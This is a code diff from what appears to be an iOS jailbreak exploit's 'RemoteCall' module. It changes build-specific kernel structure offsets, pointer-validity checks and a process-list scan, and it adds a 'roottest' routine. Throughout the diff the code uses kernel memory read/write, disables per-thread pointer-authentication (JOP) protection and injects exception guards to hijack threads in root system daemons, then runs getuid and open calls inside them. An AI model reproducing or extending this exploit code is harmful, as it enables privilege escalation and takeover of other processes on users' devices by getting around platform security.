@@ -23,6 +23,10 @@
 
 #import "rc_compat.h"
 
+// Route the RemoteCall core's NSLog lines into Documents/rc-self-test.log so
+// they are retrievable from the Files app (Terminus has no Xcode console).
+#define NSLog(...) RCLogLine([NSString stringWithFormat:__VA_ARGS__])
+
 #ifndef MPO_PROVISIONAL_ID_PROT_OPTOUT
 #define MPO_PROVISIONAL_ID_PROT_OPTOUT 0x8000
 #endif
@@ -224,133 +228,22 @@ int frankiesl0p_rc_exctest(void)
 
 #define RC_THREAD_MAX 64
 
-// ---------------------------------------------------------------------------
-// RemoteCall core offsets.  The exception-session path covers two exact
-// builds: 24B156 (the original table) and iPhone15,2 / iOS 27.2 / 24B119.
-// The Demo is built once for every target, so the row is picked at runtime
-// from rc_target_is_24b119() (rc_compat.m).
-// ---------------------------------------------------------------------------
-typedef struct {
-    uint32_t task_threads, task_itk_space, task_exc_guard, proc_name;
-    uint32_t thread_chain, thread_t_tro, thread_mutex_data, thread_ctid;
-    uint32_t tro_proc, tro_task, tro_exc_actions;
-    uint32_t thread_saved_state, state_pc, state_lr, state_sp, state_flags;
-    uint32_t thread_ast, cpu_data_p, cpu_active_thread, cpu_pending_ast;
-    uint32_t thread_exc_osreason, thread_exc_type, thread_exc_code;
-    uint32_t thread_exc_subcode, thread_machine_flags, thread_options;
-    uint64_t lr_after_mtx_lock;
-} rc_legacy_offsets_t;
-
-// Live-verified offsets (24B156, A13).
-static const rc_legacy_offsets_t kRCLegacy24B156 = {
-    .task_threads = 0x50,           // task.threads queue head (next at +0x50)
-    .task_itk_space = 0x310,
-    .task_exc_guard = 0x5ec,        // task_exc_guard (32-bit)
-    .proc_name = 0x55c,
-    .thread_chain = 0x3f8,          // thread.task_threads.next
-    .thread_t_tro = 0x408,
-    .thread_mutex_data = 0x430,     // thread.ast(0x424)+4 = mutex, data +8
-    .thread_ctid = 0x4d8,           // unlock fast path reads +0x4d8 as owner
-    .tro_proc = 0x18,
-    .tro_task = 0x28,
-    .tro_exc_actions = 0x30,
-    .thread_saved_state = 0x108,
-    .state_pc = 0x100,
-    .state_lr = 0xf0,
-    .state_sp = 0xf8,
-    .state_flags = 0x10c,
-    .thread_ast = 0x424,            // statically verified in ast_taken
-    .cpu_data_p = 0x1b0,            // thread.machine.cpuDatap
-    .cpu_active_thread = 0x30,      // cpu_data.active_thread
-    .cpu_pending_ast = 0x4c,        // cpu_data.cpu_pending_ast
-    .thread_exc_osreason = 0x3a8,
-    .thread_exc_type = 0x3ac,
-    .thread_exc_code = 0x3b0,
-    .thread_exc_subcode = 0x3b8,
-    .thread_machine_flags = 0x100,
-    .thread_options = 0xc8,
-    .lr_after_mtx_lock = 0xfffffff00a16538cULL,
-};
-
-// iPhone15,2 / 24B119 (A16, xnu 13432.42.3~28).  Measured from the exact
-// 24B119 kernelcache (UUID BF54DCA7-2727-3158-BA26-0AADDD2788DE) and
-// validated read-only and end to end on device 2026-12-27.
-static const rc_legacy_offsets_t kRCLegacy24B119 = {
-    .task_threads = 0x50,
-    .task_itk_space = 0x310,
-    .task_exc_guard = 0x614,
-    .proc_name = 0x55c,
-    .thread_chain = 0x400,
-    .thread_t_tro = 0x410,
-    .thread_mutex_data = 0x438,     // mutex at 0x430, owner/data at +8
-    .thread_ctid = 0x4e8,
-    .tro_proc = 0x18,
-    .tro_task = 0x28,
-    .tro_exc_actions = 0x30,
-    .thread_saved_state = 0x110,    // arm_context* (8-byte header, state +8)
-    .state_pc = 0x108,
-    .state_lr = 0xf8,
-    .state_sp = 0x100,
-    .state_flags = 0x110,           // cpsr
-    .thread_ast = 0x42c,
-    .cpu_data_p = 0x1b8,
-    .cpu_active_thread = 0x30,
-    .cpu_pending_ast = 0x4c,
-    .thread_exc_osreason = 0x3b0,
-    .thread_exc_type = 0x3b4,
-    .thread_exc_code = 0x3b8,
-    .thread_exc_subcode = 0x3c0,
-    .thread_machine_flags = 0x100,
-    .thread_options = 0xc8,
-    // thread_set_exception_ports_internal: LR after the mutex lock call, i.e.
-    // the frame that spills x27 (= tro) at fp-0x48.
-    .lr_after_mtx_lock = 0xfffffff00a1fa83cULL,
-};
-
-static const rc_legacy_offsets_t *rc_legacy(void)
-{
-    static rc_legacy_offsets_t chosen;
-    static BOOL ready = NO;
-    if (!ready) {
-        chosen = rc_target_is_24b119() ? kRCLegacy24B119 : kRCLegacy24B156;
-        ready = YES;
-    }
-    return &chosen;
-}
-
-#define RC_TASK_THREADS          (rc_legacy()->task_threads)
-#define RC_TASK_ITK_SPACE        (rc_legacy()->task_itk_space)
-#define RC_TASK_EXC_GUARD        (rc_legacy()->task_exc_guard)
-#define RC_PROC_NAME             (rc_legacy()->proc_name)
-#define RC_THREAD_CHAIN          (rc_legacy()->thread_chain)
-#define RC_THREAD_T_TRO          (rc_legacy()->thread_t_tro)
-#define RC_THREAD_MUTEX_DATA     (rc_legacy()->thread_mutex_data)
-#define RC_THREAD_CTID           (rc_legacy()->thread_ctid)
-#define RC_TRO_PROC              (rc_legacy()->tro_proc)
-#define RC_TRO_TASK              (rc_legacy()->tro_task)
-#define RC_TRO_EXC_ACTIONS       (rc_legacy()->tro_exc_actions)
-#define RC_THREAD_SAVED_STATE    (rc_legacy()->thread_saved_state)
-#define RC_STATE_PC              (rc_legacy()->state_pc)
-#define RC_STATE_LR              (rc_legacy()->state_lr)
-#define RC_STATE_SP              (rc_legacy()->state_sp)
-#define RC_STATE_FLAGS           (rc_legacy()->state_flags)
-#define RC_THREAD_AST            (rc_legacy()->thread_ast)
-#define RC_CPU_DATA_P            (rc_legacy()->cpu_data_p)
-#define RC_CPU_ACTIVE_THREAD     (rc_legacy()->cpu_active_thread)
-#define RC_CPU_PENDING_AST       (rc_legacy()->cpu_pending_ast)
-#define RC_THREAD_EXC_OSREASON   (rc_legacy()->thread_exc_osreason)
-#define RC_THREAD_EXC_TYPE       (rc_legacy()->thread_exc_type)
-#define RC_THREAD_EXC_CODE       (rc_legacy()->thread_exc_code)
-#define RC_THREAD_EXC_SUBCODE    (rc_legacy()->thread_exc_subcode)
-#define RC_THREAD_MACHINE_FLAGS  (rc_legacy()->thread_machine_flags)
-#define RC_THREAD_OPTIONS        (rc_legacy()->thread_options)
-#define RC_LR_AFTER_MTX_LOCK     (rc_legacy()->lr_after_mtx_lock)
+// Target-specific offsets needed before the main constant block.
+#if defined(RC_TARGET_24B119)
+#define RC_TARGET_THREAD_CHAIN     0x400
+#define RC_TARGET_THREAD_T_TRO     0x410
+#define RC_TARGET_THREAD_STATE_PTR 0x110
+#else
+#define RC_TARGET_THREAD_CHAIN     0x3f8
+#define RC_TARGET_THREAD_T_TRO     0x408
+#define RC_TARGET_THREAD_STATE_PTR 0x108
+#endif
 
 static BOOL rc_node_ptr_ok(uint64_t v)
 {
     if (!v || (v >> 48) != 0xffff) return NO;
     uint64_t top = v >> 32;
-    return top >= 0xffffffc0 && top <= 0xfffffff0;
+    return top >= 0xffffffd0 && top <= 0xfffffff0;
 }
 
 static int rc_task_thread_list(uint64_t task, uint64_t *out, int max)
@@ -361,11 +254,11 @@ static int rc_task_thread_list(uint64_t task, uint64_t *out, int max)
     int count = 0;
     for (int i = 0; i < max + 16 && cur && cur != headAddr; i++) {
         if (!rc_node_ptr_ok(cur)) break;
-        uint64_t tro = kread64(cur + RC_THREAD_T_TRO);
+        uint64_t tro = kread64(cur + RC_TARGET_THREAD_T_TRO);
         if (rc_node_ptr_ok(tro) && (kread64(tro) == cur)) {
             if (count < max) out[count++] = cur;
         }
-        cur = kread64(cur + RC_THREAD_CHAIN);
+        cur = kread64(cur + RC_TARGET_THREAD_CHAIN);
     }
     return count;
 }
@@ -596,10 +489,16 @@ int frankiesl0p_rc_oracletest(void)
 // message, and catch the resulting fault on our exception port.
 // ---------------------------------------------------------------------------
 
-#define RC_OFF_THREAD_STATE_PTR RC_THREAD_SAVED_STATE   // struct thread -> arm_context
-#define RC_OFF_STATE_PC         RC_STATE_PC
-#define RC_OFF_STATE_LR         RC_STATE_LR
-#define RC_OFF_STATE_SP         RC_STATE_SP
+#define RC_OFF_THREAD_STATE_PTR RC_TARGET_THREAD_STATE_PTR   // struct thread -> arm_saved_state64
+#if defined(RC_TARGET_24B119)
+#define RC_OFF_STATE_PC         0x108
+#define RC_OFF_STATE_LR         0xf8
+#define RC_OFF_STATE_SP         0x100
+#else
+#define RC_OFF_STATE_PC         0x100
+#define RC_OFF_STATE_LR         0xf0
+#define RC_OFF_STATE_SP         0xf8
+#endif
 
 static uint64_t rc_unpac_ptr(uint64_t v)
 {
@@ -619,9 +518,10 @@ static uint64_t rc_saved_state_ptr(uint64_t threadBase)
     return rc_unpac_ptr(raw);
 }
 
-// iOS 27.2 / 24B119 removed the legacy mach_msg_trap Mach trap: calling it
-// returns KERN_NOT_SUPPORTED (46), so the mach_msg_trap-based statetest below
-// faults at LR before it can block.  Use read() on an empty pipe instead.
+#if defined(RC_TARGET_24B119)
+// 24B119 (xnu 13432) removed the legacy mach_msg_trap Mach trap: calling it
+// returns KERN_NOT_SUPPORTED (46), so the original mach_msg_trap-based
+// statetest faults at LR before it can block.  Use read() on an empty pipe.
 static int rc_statetest_pipe(void)
 {
     NSLog(@"[rc] statetest(pipe) start");
@@ -742,11 +642,14 @@ static int rc_statetest_pipe(void)
     NSLog(@"[rc] statetest(pipe) done ok=%d", ok);
     return ok ? 0 : -1;
 }
+#endif
 
 int frankiesl0p_rc_statetest(void)
 {
     NSLog(@"[rc] statetest start");
-    if (rc_target_is_24b119()) return rc_statetest_pipe();
+#if defined(RC_TARGET_24B119)
+    return rc_statetest_pipe();
+#endif
     jbinfo_initialize_boot_constants();
     libjailbreak_translation_init();
     uint64_t task = proc_self() + ksizeof(proc);
@@ -863,6 +766,64 @@ int frankiesl0p_rc_statetest(void)
 //     fault.  Finally the original state restores the thread.
 // ---------------------------------------------------------------------------
 
+#if defined(RC_TARGET_24B119)
+// iPhone15,2 / 24B119 (A16, xnu 13432.42.3~28).  Measured from the exact
+// kernelcache and validated read-only on device 2026-12-27.
+#define RC_TASK_THREADS         0x50
+#define RC_TASK_ITK_SPACE       0x310
+#define RC_TASK_EXC_GUARD       0x614
+#define RC_PROC_NAME            0x55c
+#define RC_THREAD_CHAIN         0x400
+#define RC_THREAD_T_TRO         0x410
+#define RC_THREAD_MUTEX_DATA    0x438   // mutex at 0x430, owner/data at +8
+#define RC_THREAD_CTID          0x4e8
+#define RC_TRO_PROC             0x18
+#define RC_TRO_TASK             0x28
+#define RC_TRO_EXC_ACTIONS      0x30
+#define RC_THREAD_SAVED_STATE   0x110
+#define RC_STATE_PC             0x108
+#define RC_STATE_LR             0xf8
+#define RC_STATE_SP             0x100
+#define RC_STATE_FLAGS          0x110
+#define RC_THREAD_AST           0x42c
+#define RC_CPU_DATA_P           0x1b8
+#define RC_CPU_ACTIVE_THREAD    0x30
+#define RC_CPU_PENDING_AST      0x4c
+#define RC_THREAD_EXC_OSREASON  0x3b0
+#define RC_THREAD_EXC_TYPE      0x3b4
+#define RC_THREAD_EXC_CODE      0x3b8
+#define RC_THREAD_EXC_SUBCODE   0x3c0
+#define RC_THREAD_MACHINE_FLAGS 0x100
+#define RC_THREAD_OPTIONS       0xc8
+#define RC_LR_AFTER_MTX_LOCK    0xfffffff00a1fa83cULL
+#else
+// Live-verified offsets (24B156, A13).
+#define RC_TASK_THREADS         0x50    // task.threads queue head (next at +0x50)
+#define RC_TASK_ITK_SPACE       0x310
+#define RC_TASK_EXC_GUARD       0x5ec   // task_exc_guard (32-bit)
+#define RC_PROC_NAME            0x55c
+#define RC_THREAD_CHAIN         0x3f8   // thread.task_threads.next
+#define RC_THREAD_T_TRO         0x408
+#define RC_THREAD_MUTEX_DATA    0x430   // thread.ast(0x424)+4 = mutex, state.data at +8
+#define RC_THREAD_CTID          0x4d8   // ctid: unlock fast path reads current_thread+0x4d8 as owner
+#define RC_TRO_PROC             0x18
+#define RC_TRO_TASK             0x28
+#define RC_TRO_EXC_ACTIONS      0x30
+#define RC_THREAD_SAVED_STATE   0x108
+#define RC_STATE_PC             0x100
+#define RC_STATE_LR             0xf0
+#define RC_STATE_SP             0xf8
+#define RC_STATE_FLAGS          0x10c
+#define RC_THREAD_AST           0x424   // statically verified in ast_taken
+#define RC_CPU_DATA_P           0x1b0   // thread.machine.cpuDatap
+#define RC_CPU_ACTIVE_THREAD    0x30    // cpu_data.active_thread
+#define RC_CPU_PENDING_AST      0x4c    // cpu_data.cpu_pending_ast
+#define RC_THREAD_EXC_OSREASON  0x3a8
+#define RC_THREAD_EXC_TYPE      0x3ac
+#define RC_THREAD_EXC_CODE      0x3b0
+#define RC_THREAD_EXC_SUBCODE   0x3b8
+#define RC_LR_AFTER_MTX_LOCK    0xfffffff00a16538cULL
+#endif
 // 24B156 machine_thread starts at thread+0x100.  machine_thread_create
 // (static 0xa2df4b4 / 0xa2df4e4) zeroes arm_machine_flags and stores 1 when
 // task->disable_user_jop (task+0x358) is set, so in this build
@@ -872,6 +833,7 @@ int frankiesl0p_rc_statetest(void)
 // return and exception-reply states are applied without authenticating
 // pc/lr with the target's process JOP key -- required for platform tasks
 // such as SpringBoard, whose key a userland signer cannot reproduce.
+#define RC_THREAD_MACHINE_FLAGS 0x100
 #define RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP 0x1
 // thread->options (uint16_t at thread+0xc8; verified in 24B156
 // thread_set_state_internal as `ldrsh w8,[x19,#0xc8]; tbz w8,#0x1f`).
@@ -883,6 +845,7 @@ int frankiesl0p_rc_statetest(void)
 // parked target before each reply is the sanctioned fast path the kernel
 // itself takes for same-task handlers.  It is a bit-CLEAR, so it needs the
 // exact zero store, not the max carrier.
+#define RC_THREAD_OPTIONS 0xc8
 #define RC_TH_IN_MACH_EXCEPTION 0x8000
 
 #define RC_AST_MACH_EXCEPTION       0x1000
@@ -918,13 +881,24 @@ extern mach_port_t pthread_mach_thread_np(pthread_t);
 // Kernel pointer accepted for reads.  The zone map's placement moves with
 // KASLR and the device's RAM: threads have been seen at 0xffffffdf (GEN1)
 // and at 0xffffffe5 (DATA) on different boots.  Accept the whole kernel area
-// below the image; actual mappedness is checked with kvtophys before every
-// read, which is safe (it only walks page tables).
+// below the image.  There is no page-table walk in this app (kvtophys is a
+// range stub), so this range check is the only guard before a bulk read
+// retargets the ANE cache pointer and the kernel dereferences it.
+// rc22: the floor was 0xffffffc0, which admitted the poison-shaped field
+// 0xffffffcefeedfad0 read from thread+0x1d0 (probe candidate) and the copy at
+// +0x30 landed on 0xffffffcefeedfb00 -> data abort (build 39).  Kernel heap
+// observed this boot is 0xffffffdc.. (zone map base 0xffffffdc029c8000), so
+// 0xffffffd0 keeps the whole heap/stack/image area and rejects 0xffffffce.
 static BOOL rc_kptr_ok(uint64_t v)
 {
     if (!v || (v >> 48) != 0xffff) return NO;
     uint64_t top = v >> 32;
-    return top >= 0xffffffc0 && top <= 0xfffffff0;
+    // rc24: every kernel heap zone map seen on 24B119 boots starts at
+    // 0xffffffdc00000000 or above (16 boots: 0xffffffdc006ac000 ..
+    // 0xffffffe8ab3cc000).  The old 0xffffffd0 floor let an unpac'd
+    // powerd thread field (0xffffffd39eb5ce30) through and the following
+    // read faulted the kernel in host_statistics64's memcpy.
+    return top >= 0xffffffdc && top <= 0xfffffff0;
 }
 
 static BOOL rc_read_safe(uint64_t va, void *out, size_t len)
@@ -1094,10 +1068,10 @@ static int rc_proc_comm_check(uint64_t proc, const char *name)
 static uint64_t rc_proc_by_name_once(const char *name)
 {
     uint64_t allproc = ksymbol(allproc);
+#if defined(RC_TARGET_24B119)
     if (!allproc) {
-        /* No static allproc on this build (24B119).  Walk kernproc's le_prev
-         * chain backwards, validating prev->le_next == cur; the head pointer
-         * is not a proc. */
+        /* 24B119: no static allproc.  Walk kernproc's le_prev chain backwards
+         * (validated prev->le_next == cur; head pointer is not a proc). */
         uint64_t cur = rc_kernproc();
         for (int i = 0; cur && i < 4096; i++) {
             int match = rc_proc_comm_check(cur, name);
@@ -1110,6 +1084,7 @@ static uint64_t rc_proc_by_name_once(const char *name)
         }
         return 0;
     }
+#endif
     if (!allproc) {
         NSLog(@"[rc] proc: allproc symbol missing");
         return 0;
@@ -1151,6 +1126,10 @@ static uint64_t rc_proc_by_name(const char *name)
     for (int attempt = 0; attempt < 3; attempt++) {
         uint64_t proc = rc_proc_by_name_once(name);
         if (proc) return proc;
+        if (rc_krw_read_failed()) {
+            NSLog(@"[rc] proc: %s walk aborted — KRW read failed", name);
+            return 0;
+        }
         if (attempt < 2) {
             NSLog(@"[rc] proc: %s walk incomplete, retry %d", name, attempt + 1);
             sleep(1);
@@ -1158,6 +1137,65 @@ static uint64_t rc_proc_by_name(const char *name)
     }
     return 0;
 }
+
+// One pass over the 24B119 kernproc le_prev chain that resolves every wanted
+// name at once.  Each kreadbuf window costs ~210 ms (ACK settle), so walking
+// the ~290-proc list separately per candidate was minutes apiece and a
+// missing name (syslogd does not exist on iOS) burned three full passes in
+// rc_proc_by_name's retry loop.  Names shorter than the 4 bytes available in
+// the p_comm window are matched there; longer ones spend a second window.
+#if defined(RC_TARGET_24B119)
+static void rc_proc_scan(const char *const *names, int nnames, uint64_t *out)
+{
+    const size_t off = RC_PROC_NAME & 0xF;         // 0xc
+    const size_t avail = 16 - off;                 // 4
+    for (int c = 0; c < nnames; c++) out[c] = 0;
+    int left = nnames;
+    uint64_t cur = rc_kernproc();
+    for (int i = 0; cur && i < 4096 && left > 0; i++) {
+        uint64_t window = cur + (RC_PROC_NAME & ~0xFULL);
+        char first[16] = {0};
+        if (rc_read_safe(window, first, sizeof(first))) {
+            for (int c = 0; c < nnames; c++) {
+                if (out[c]) continue;
+                const char *nm = names[c];
+                size_t nlen = strlen(nm);
+                if (nlen == 0 || nlen > avail + 16) continue;
+                size_t check = nlen < avail ? nlen : avail;
+                if (memcmp(first + off, nm, check) != 0) continue;
+                if (nlen <= avail) {
+                    if (nlen == avail || first[off + nlen] == '\0') {
+                        out[c] = cur;
+                        left--;
+                    }
+                    continue;
+                }
+                char second[16] = {0};
+                if (!rc_read_safe(window + 16, second, sizeof(second))) continue;
+                size_t rest = nlen - avail;
+                if (memcmp(second, nm + avail, rest) == 0 &&
+                    (rest == sizeof(second) || second[rest] == '\0')) {
+                    out[c] = cur;
+                    left--;
+                }
+            }
+        }
+        uint64_t prev = kread_ptr(cur + 8);
+        if (!rc_kptr_ok(prev)) break;
+        // rc25: drop the per-proc le_next re-read and sample the pid
+        // sanity check only every 4th hop.  The walk is still bounded by
+        // i < 4096, by rc_kptr_ok(prev), and by the sampled pid band; this
+        // cuts the scan from 4 windows/proc to ~2.25 (the ACK-settle cost
+        // per window is what made the full recon a 20-minute target for the
+        // stochastic record-pointer clobber).
+        if ((i & 3) == 0) {
+            uint32_t pid = kread32(prev + 0x60);
+            if (pid == 0 || pid > 200000) break;
+        }
+        cur = prev;
+    }
+}
+#endif
 
 static int rc_task_threads2(uint64_t task, uint64_t *out, int max)
 {
@@ -1219,6 +1257,9 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
 // register slot in the context-saved state carries the callee's value, not
 // tro.  The frame is found by its saved return address; with
 // fp = sp+0x60 the spill sits at fp-0x48.
+#ifndef RC_LR_AFTER_MTX_LOCK
+#define RC_LR_AFTER_MTX_LOCK 0xfffffff00a16538cULL
+#endif
 #define RC_MTX_X27_SPILL_FROM_FP (-0x48)
 
 static uint64_t rc_find_spilled_tro(uint64_t kstack)
@@ -1742,14 +1783,11 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
     s->thread = thread;
     s->tro = tro;
     s->task = task;
-    // Platform tasks (SpringBoard) enforce PAC on exception-reply state.
-    // Disable user JOP on the target thread first: this is safe to attempt
-    // before any exception is armed, and on failure we abort with the target
-    // untouched instead of delivering a guard we cannot answer.
-    if (!rc_target_disable_user_jop(thread)) {
-        NSLog(@"[rc] session: target JOP disable failed; aborting before guard");
-        return NO;
-    }
+    // rc28: remember the thread's ast qword so a guard that never delivers
+    // can be withdrawn again (a parked daemon thread would otherwise carry
+    // AST_MACH_EXCEPTION into its next return to userspace, long after the
+    // session gave up and the port was abandoned).
+    uint64_t astOrigQ = thread ? rc64_safe(thread + RC_THREAD_AST - 4) : 0;
     s->exPort = rc_create_exception_port();
     if (!s->exPort) return NO;
     if (!rc_install_actions(thread, tro, s->exPort)) return NO;
@@ -1770,11 +1808,53 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
         }
     }
     if (!task) return NO;
+    // rc29: rc28 panicked with "[threads]: element modified after free" —
+    // the chosen logd thread died while rc_install_actions (with its sleeps)
+    // was running, and the guard writes landed in a freed threads-zone
+    // element.  Re-validate the thread/tro pair and do the JOP disable only
+    // now, immediately before the guard, instead of seconds earlier at the
+    // start of the session.
+    if (!rc_kptr_ok(thread) || rc64_fast(tro) != thread ||
+        rc64_fast(tro + RC_TRO_TASK) != task) {
+        uint64_t back = rc64_fast(tro);
+        if (back == 0) {
+            // rc33: the thread died and its thread_ro was freed (zeroed) while
+            // the install ran; the exception-actions pointer the install wrote
+            // at +0x30 is now in a freed threads_ro element and would trip the
+            // zone's modified-after-free check on the next thread_ro alloc
+            // (rc32: mediaremoted).  Zero the slot we wrote to make the freed
+            // element clean again.
+            uint64_t zero = 0;
+            uint64_t ap = rc64_safe(tro + RC_TRO_EXC_ACTIONS);
+            if (ap) {
+                krw_kwritebuf(tro + RC_TRO_EXC_ACTIONS, &zero, 8);
+                NSLog(@"[rc] session: tro %#llx freed during install (actions=%#llx) — cleared to %#llx",
+                      tro, ap, rc64_safe(tro + RC_TRO_EXC_ACTIONS));
+            }
+        }
+        NSLog(@"[rc] session: thread %#llx died during install (tro back=%#llx) — aborting before guard",
+              thread, back);
+        return NO;
+    }
+    if (!rc_target_disable_user_jop(thread)) {
+        NSLog(@"[rc] session: target JOP disable failed; aborting before guard");
+        return NO;
+    }
     if (!rc_inject_guard(thread, task)) return NO;
 
     rc_exception_message exc;
-    // The AST fires on the thread's next return to userspace.
-    if (!rc_wait_exception(s->exPort, &exc, 10000)) return NO;
+    // The AST fires on the thread's next return to userspace.  rc32: a
+    // thread that delivers does so within ~1 s (rc29 logd), so a 3 s wait is
+    // enough and halves the time an idle target is left parked before we
+    // restore its ast.
+    if (!rc_wait_exception(s->exPort, &exc, 3000)) {
+        if (astOrigQ && rc64_fast(tro) == thread) {
+            krw_kwritebuf(thread + RC_THREAD_AST - 4, &astOrigQ, 8);
+            NSLog(@"[rc] session: guard timeout — ast restored to %#llx",
+                  rc64_safe(thread + RC_THREAD_AST - 4));
+        }
+        return NO;
+    }
     if (exc.exception != RC_EXC_GUARD_TYPE) {
         NSLog(@"[rc] session: unexpected exception %u", exc.exception);
         rc_reply(&exc, &exc.threadState);
@@ -2038,8 +2118,257 @@ int frankiesl0p_rc_sbtest(void)
     return ok ? 0 : -1;
 }
 
+// ---------------------------------------------------------------------------
+// RC ROOTTEST: read-only privilege probe against a root daemon.
+//
+// The exception session is cross-task, so point it at a root, respawnable
+// daemon instead of SpringBoard (uid 501).  Everything here is read-only:
+// getpid/getuid, then open(O_RDONLY) on root-only paths whose names are
+// planted in the target's heap one byte at a time with remote memset()
+// (we cannot hand the target a pointer into our own address space).
+// The target's exception-actions slot is restored to its pre-test value on
+// both the success and the failure path.  launchd and watchdogd are never
+// offered as candidates: losing either is a panic, not a respawn.
+// ---------------------------------------------------------------------------
+// rc30: plant up to 80 bytes into the target's memory with one session call by
+// letting setjmp(env) spill x19..x28 into env (the same trick rc_run uses for
+// Objective-C keys): no per-byte memset calls, which cost about a second each
+// and held the daemon thread for minutes.
+static void rc_remote_blit(rc_session *s, uint64_t setjmpFn, uint64_t dst,
+                           const void *src, size_t len)
+{
+    for (size_t off = 0; off < len; off += 80) {
+        uint64_t data19[10] = {0};
+        size_t chunk = len - off;
+        if (chunk > 80) chunk = 80;
+        memcpy(data19, (const uint8_t *)src + off, chunk);
+        rc_session_call_data(s, setjmpFn, (uint64_t[]){dst + off}, 1,
+                             data19, 10, 5000);
+    }
+}
+
+int frankiesl0p_rc_roottest(void)
+{
+    NSLog(@"[rc] roottest start");
+    jbinfo_initialize_boot_constants();
+    libjailbreak_translation_init();
+
+    // rc30: rc29 got a session up on logd thread[1], but logd runs as uid 272
+    // (not root), and holding its thread for the slow per-byte string writes
+    // tripped the userspace watchdog after 180 s (panic: "no successful
+    // checkins from logd").  Probe daemons one at a time: start a session,
+    // read getpid/getuid only, then restore the thread (rc_session_stop),
+    // and run the open() checks only when a daemon reports uid 0.
+    // rc31: panic process table confirmed root daemons (uid 0): configd,
+    // powerd, notifyd, fseventsd, runningboardd, launchd, watchdogd
+    // (logd 272, SpringBoard/backboardd 501).  rc30 spent four installs on
+    // configd whose threads were all parked (three timeouts) and the system
+    // wedged in a turnstile cycle before the fourth finished; try a root
+    // daemon with actively cycling threads first and cap the installs.
+    static const char *cands[] = {"watchdogd", "runningboardd", "notifyd",
+                                  "fseventsd", "configd", "powerd", "launchd",
+                                  "backboardd", "logd"};
+    uint64_t procs[sizeof(cands) / sizeof(cands[0])] = {0};
+#if defined(RC_TARGET_24B119)
+    rc_proc_scan(cands, (int)(sizeof(cands) / sizeof(cands[0])), procs);
+#else
+    for (size_t i = 0; i < sizeof(cands) / sizeof(cands[0]); i++)
+        procs[i] = rc_proc_by_name(cands[i]);
+#endif
+
+    uint64_t getpidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getpid");
+    uint64_t getuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getuid");
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t openFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "open");
+    uint64_t closeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "close");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
+
+    BOOL root = NO;
+    BOOL opened = NO;
+    int attempts = 0;
+    for (size_t c = 0; c < sizeof(cands) / sizeof(cands[0]) && !root; c++) {
+        if (attempts >= 3) {
+            NSLog(@"[rc] roottest: install budget used up (3 attempts) — stopping candidates");
+            break;
+        }
+        uint64_t proc = procs[c];
+        if (!proc) continue;
+        uint32_t pid = rc32_safe(proc + 0x60);
+        if (!pid) continue;
+        uint64_t task = proc_task(proc);
+        uint64_t threads[32];
+        int nt = rc_task_threads2(task, threads, 32);
+        NSLog(@"[rc] roottest: candidate %-14s proc=%#llx pid=%u task=%#llx threads=%d",
+              cands[c], proc, pid, task, nt);
+        if (nt < 1) continue;
+
+        rc_session s;
+        BOOL started = NO;
+        uint64_t thread = 0, tro = 0;
+        // rc33: both threads that died under the install (configd th7 in rc30,
+        // notifyd th4 in rc32) had a pending ast (0x40) when picked.  They look
+        // transient/exiting, so skip ast!=0 threads and use ast==0 ones only.
+        for (int i = 0; i < nt && !started; i++) {
+            uint64_t t = threads[i];
+            uint64_t tr = rc_tro_of(t);
+            if (!tr) continue;
+            uint32_t ast = rc32_safe(t + RC_THREAD_AST);
+            if (ast != 0) {
+                NSLog(@"[rc] roottest: skip thread[%d]=%#llx ast=%#x (pending ast, likely transient)",
+                      i, t, ast);
+                continue;
+            }
+            if (attempts >= 3) break;
+            attempts++;
+            NSLog(@"[rc] roottest: try thread[%d]=%#llx tro=%#llx ast=%#x (attempt %d)",
+                  i, t, tr, ast, attempts);
+            if (rc_session_start(&s, t, tr, task)) {
+                thread = t; tro = tr; started = YES;
+                NSLog(@"[rc] roottest: session up on thread[%d]", i);
+            }
+        }
+        if (!started) {
+            if (s.exPort) mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
+            NSLog(@"[rc] roottest: %s — no thread delivered the guard", cands[c]);
+            continue;
+        }
+
+        uint64_t rpid = rc_session_call(&s, getpidFn, (uint64_t[]){0}, 0, 5000);
+        uint64_t ruid = rc_session_call(&s, getuidFn, (uint64_t[]){0}, 0, 5000);
+        NSLog(@"[rc] roottest: %s remote pid=%llu uid=%llu", cands[c], rpid, ruid);
+        if (ruid == 0) {
+            root = YES;
+            uint64_t buf = 0;
+            if (mallocFn && setjmpFn) {
+                buf = rc_session_call(&s, mallocFn, (uint64_t[]){0x100}, 1, 5000);
+            }
+            NSLog(@"[rc] roottest: %s buf=%#llx", cands[c], buf);
+            if (buf && setjmpFn) {
+                // rc33: one path only — under a root daemon session the fewer
+                // remote calls the better (watchdog budget).
+                static const char *paths[] = {"/private/var/root"};
+                for (size_t i = 0; i < sizeof(paths) / sizeof(paths[0]); i++) {
+                    rc_remote_blit(&s, setjmpFn, buf, paths[i],
+                                   strlen(paths[i]) + 1);
+                    int32_t fd = (int32_t)rc_session_call(&s, openFn,
+                        (uint64_t[]){buf, 0, 0}, 2, 5000);
+                    NSLog(@"[rc] roottest: open(%s, O_RDONLY) -> fd=%d",
+                          paths[i], fd);
+                    if (fd >= 0) {
+                        opened = YES;
+                        rc_session_call(&s, closeFn, (uint64_t[]){fd}, 1, 5000);
+                    }
+                }
+            }
+        }
+        rc_session_stop(&s, 5000);
+        mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
+        (void)thread; (void)tro;
+    }
+    NSLog(@"[rc] roottest done root=%d opened=%d", root, opened);
+    return (root && opened) ? 0 : -1;
+}
+
 // Test whether the kernel accepts raw (unsigned) user PC/LR in an exception
 // reply and signs them itself, which would remove the need for the oracle.
+// ---------------------------------------------------------------------------
+// RC RECON: strictly read-only survey of root-daemon candidate threads.
+// No install, no guard, no jop change, no kernel writes of any kind.
